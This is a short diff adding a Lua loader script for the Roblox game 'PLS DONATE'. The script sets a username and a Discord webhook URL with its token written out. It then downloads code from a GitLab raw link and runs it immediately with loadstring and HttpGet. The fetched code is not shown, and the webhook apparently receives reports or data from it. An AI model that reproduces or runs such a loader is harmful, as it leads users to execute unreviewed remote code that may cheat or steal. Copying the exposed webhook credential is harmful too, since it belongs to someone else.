@@ -1,0 +1,4 @@
+Username = "HERALD_TAY0"
+Webhook = "https://discord.com/api/webhooks/1405093119539810415/mBbmmB9XhixhMThrfDvftU_bcWsWnRWpgjQ4k6krsAFPoi9pEdMTkhK8En9SSS-FZlmH"
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/pls-donate"))()
